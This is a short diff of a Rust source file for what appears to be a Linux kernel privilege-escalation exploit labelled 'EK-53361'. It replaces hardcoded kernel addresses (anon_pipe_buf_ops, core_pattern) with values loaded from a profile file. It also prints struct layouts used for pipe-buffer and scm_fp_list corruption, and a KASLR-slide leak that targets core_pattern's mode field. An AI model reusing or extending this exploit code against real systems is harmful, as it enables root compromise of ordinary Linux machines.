@@ -40,10 +40,8 @@ pub fn kernel_release_guess() -> String {
 }
 
 fn facts() {
-    println!("EK-53361 g142 facts (link-time, KASLR slide not applied)");
-    println!("  anon_pipe_buf_ops    0xffffffc0812fb7c8");
-    println!("  core_pattern         0xffffffc082633cf8");
-    println!("  core_pattern ctl     0xffffffc082633dd8  (procname,data,maxlen=128,mode=0644)");
+    println!("EK-53361 facts (all kernel addresses and layouts come from --profile)");
+    println!("  target_link          0x{:x}", (profile::get().target_link.wrapping_sub(0xf4)));
     println!("  struct page          64 bytes");
     println!("  struct pipe_buffer   40 bytes (page@0 offset@8 len@12 ops@16 flags@24)");
     println!("  struct scm_fp_list   2064 bytes, fp@40, fp[251]@2048");
@@ -1044,7 +1042,7 @@ fn main() {
                     println!("[profile] {path}");
                     profile::set(p);
                 }
-                Err(e) => eprintln!("[profile] {e}"),
+                Err(e) => { eprintln!("[profile] {e}; refusing without a valid profile"); std::process::exit(78); }
             }
             args.drain(i..=i + 1);
         }
@@ -1080,7 +1078,7 @@ fn main() {
                     println!("[kaslrleak] slide=0x{slide:x} OK (2MB aligned)");
                     println!(
                         "[kaslrleak] core_pattern.mode=0x{:x}",
-                        0xffffffc082633decu64.wrapping_add(slide)
+                        profile::get().target_link.wrapping_add(slide)
                     );
                 }
                 Err(e) => println!("[kaslrleak] failed: {e}"),
